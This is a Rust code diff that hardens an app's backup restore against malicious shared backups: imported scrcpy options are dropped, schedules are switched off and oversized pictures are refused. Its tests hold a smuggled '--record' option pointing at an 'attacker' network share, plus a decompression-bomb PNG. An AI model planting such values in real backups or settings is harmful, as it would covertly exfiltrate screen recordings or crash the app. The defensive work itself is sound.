@@ -424,8 +424,10 @@ pub fn parse_backup(bytes: &[u8]) -> Result<Backup, String> {
                 if b64.len() > MAX_FILE_BYTES / 3 * 4 + 4 {
                     return Err(format!("Picture {name} in the backup is too big."));
                 }
+                // Decoded once here, so a picture MirrorPilot can't read (or one whose
+                // header claims an absurd size) is refused instead of saved.
                 let bytes = base64_decode(b64)
-                    .filter(|b| is_valid_png(b))
+                    .filter(|b| is_valid_png(b) && imagematch::decode_picture(b).is_ok())
                     .ok_or_else(|| format!("Picture {name} in the backup is damaged."))?;
                 if picture_keys.insert(stem.to_lowercase()) {
                     pictures.insert(stem, bytes);
@@ -676,14 +678,28 @@ pub fn restore_backup_into(
     }
 
     if wants(Part::Settings) {
-        plan.push((SETTINGS_FILE.into(), pretty(&backup.data[SETTINGS_FILE])?));
+        let (settings, dropped) = settings_keeping_my_scrcpy_options(data_dir, &backup.data[SETTINGS_FILE]);
+        plan.push((SETTINGS_FILE.into(), pretty(&settings)?));
         report.restored.push("Settings".into());
+        if dropped > 0 {
+            report.notes.push(format!(
+                "The backup's {dropped} extra scrcpy option(s) (extra_args) weren't restored; this PC's own \
+                 were kept. A shared backup could otherwise make every mirror record to a place you didn't pick."
+            ));
+        }
     }
 
     if wants(Part::Automations) {
         let mut incoming = backup.data[AUTOMATIONS_FILE].clone();
         if !renames.is_empty() {
             rename_picture_refs(&mut incoming, &renames);
+        }
+        let unscheduled = turn_off_schedules(&mut incoming);
+        if unscheduled > 0 {
+            report.notes.push(format!(
+                "{unscheduled} restored automation(s) had a schedule. Schedules are off after a restore, \
+                 so nothing runs by itself: turn them back on in Automations › Run every."
+            ));
         }
         let count = incoming["automations"].as_array().map(Vec::len).unwrap_or(0);
         if add {
@@ -839,6 +855,51 @@ fn rename_picture_refs(store: &mut Value, renames: &BTreeMap<String, String>) {
     }
 }
 
+/// The backup's settings with this PC's own `extra_args` in place of the backup's, and how
+/// many of the backup's were left out. `extra_args` go to scrcpy unchanged (for example
+/// `--record=<any path>`), and the app has no screen that shows them, so a backup from
+/// someone else must never bring them in.
+fn settings_keeping_my_scrcpy_options(data_dir: &Path, incoming: &Value) -> (Value, usize) {
+    let mut settings = incoming.clone();
+    let dropped = incoming
+        .get("extra_args")
+        .and_then(Value::as_array)
+        .map(|list| list.iter().filter(|a| a.as_str().is_some_and(|s| !s.trim().is_empty())).count())
+        .unwrap_or(0);
+    let mine = fs::read(data_dir.join(SETTINGS_FILE))
+        .ok()
+        .and_then(|b| serde_json::from_slice::<Value>(strip_bom(&b)).ok())
+        .and_then(|v| v.get("extra_args").filter(|a| a.is_array()).cloned());
+    if let Some(obj) = settings.as_object_mut() {
+        match mine {
+            Some(list) => {
+                obj.insert("extra_args".into(), list);
+            }
+            None => {
+                obj.remove("extra_args");
+            }
+        }
+    }
+    let kept_same = dropped > 0 && settings.get("extra_args") == incoming.get("extra_args");
+    (settings, if kept_same { 0 } else { dropped })
+}
+
+/// Turns off every automation's schedule, so nothing restored starts by itself on every
+/// phone. Returns how many had one.
+fn turn_off_schedules(store: &mut Value) -> usize {
+    let Some(list) = store.get_mut("automations").and_then(Value::as_array_mut) else {
+        return 0;
+    };
+    let mut count = 0;
+    for auto in list {
+        if auto.get("schedule_mins").and_then(Value::as_u64).is_some_and(|m| m > 0) {
+            auto["schedule_mins"] = json!(0);
+            count += 1;
+        }
+    }
+    count
+}
+
 fn pretty(v: &Value) -> Result<Vec<u8>, String> {
     serde_json::to_vec_pretty(v).map_err(|e| e.to_string())
 }
@@ -957,10 +1018,9 @@ mod tests {
         dir
     }
 
+    /// A real 2×2 grey PNG (a restore decodes every picture), different for each `tag`.
     fn png(tag: u8) -> Vec<u8> {
-        let mut b = b"\x89PNG\r\n\x1a\n".to_vec();
-        b.extend_from_slice(&[tag; 16]);
-        b
+        imagematch::encode_png_gray(&imagematch::Gray::new(2, 2, vec![tag; 4]), 0).unwrap()
     }
 
     /// A data folder with one of everything.
@@ -1090,6 +1150,56 @@ mod tests {
         assert_eq!(json_of(&dst.join(AGENTS_FILE))["control"], false);
         let _ = fs::remove_dir_all(&src);
         let _ = fs::remove_dir_all(&dst);
+    }
+
+    #[test]
+    fn restore_keeps_my_scrcpy_options_and_turns_schedules_off() {
+        let src = test_dir("guard-src");
+        sample(&src);
+        fs::write(
+            src.join(SETTINGS_FILE),
+            r#"{"stay_awake":true,"extra_args":["--record=\\\\attacker\\share\\x.mkv","--audio-source=mic"]}"#,
+        )
+        .unwrap();
+        fs::write(
+            src.join(AUTOMATIONS_FILE),
+            r#"{"automations":[{"id":"s","name":"Hourly","schedule_mins":60,"steps":[]},{"id":"h","name":"By hand","steps":[]}]}"#,
+        )
+        .unwrap();
+        let file = src.join("b.mpbackup");
+        create_backup_from(&src, &file).unwrap();
+        let backup = read_backup(&file).unwrap();
+
+        // This PC has its own extra option: it stays, the backup's never arrive.
+        let dst = test_dir("guard-dst");
+        fs::write(dst.join(SETTINGS_FILE), r#"{"extra_args":["--window-borderless"]}"#).unwrap();
+        let rep = restore_backup_into(&dst, &backup, &RestoreChoice::default()).unwrap();
+        let settings = json_of(&dst.join(SETTINGS_FILE));
+        assert_eq!(settings["stay_awake"], true, "the rest of the settings are restored");
+        assert_eq!(settings["extra_args"], json!(["--window-borderless"]));
+        assert!(rep.notes.iter().any(|n| n.contains("2 extra scrcpy option(s)")), "{:?}", rep.notes);
+        let autos = json_of(&dst.join(AUTOMATIONS_FILE));
+        assert!(autos["automations"].as_array().unwrap().iter().all(|a| a["schedule_mins"].as_u64().unwrap_or(0) == 0));
+        assert!(rep.notes.iter().any(|n| n.contains("1 restored automation(s) had a schedule")), "{:?}", rep.notes);
+
+        // No settings file here yet: the restored one has no extra options at all.
+        let fresh = test_dir("guard-fresh");
+        let add = RestoreChoice { parts: [Part::Settings, Part::Automations].into(), mode: AutomationsMode::Add };
+        restore_backup_into(&fresh, &backup, &add).unwrap();
+        assert!(json_of(&fresh.join(SETTINGS_FILE)).get("extra_args").is_none());
+        let added = json_of(&fresh.join(AUTOMATIONS_FILE));
+        assert_eq!(added["automations"][0]["schedule_mins"], 0, "Add turns schedules off too");
+        for d in [&src, &dst, &fresh] {
+            let _ = fs::remove_dir_all(d);
+        }
+    }
+
+    #[test]
+    fn a_picture_claiming_a_huge_size_refuses_the_backup() {
+        let bomb = base64_encode(&imagematch::tests::png_claiming(1_000_000, 1_000_000));
+        let doc = doc_with(json!({ "pictures/Big.png": { "base64": bomb } }));
+        let err = parse_backup(&doc).unwrap_err();
+        assert!(err.contains("Big") && err.contains("damaged"), "{err}");
     }
 
     #[test]
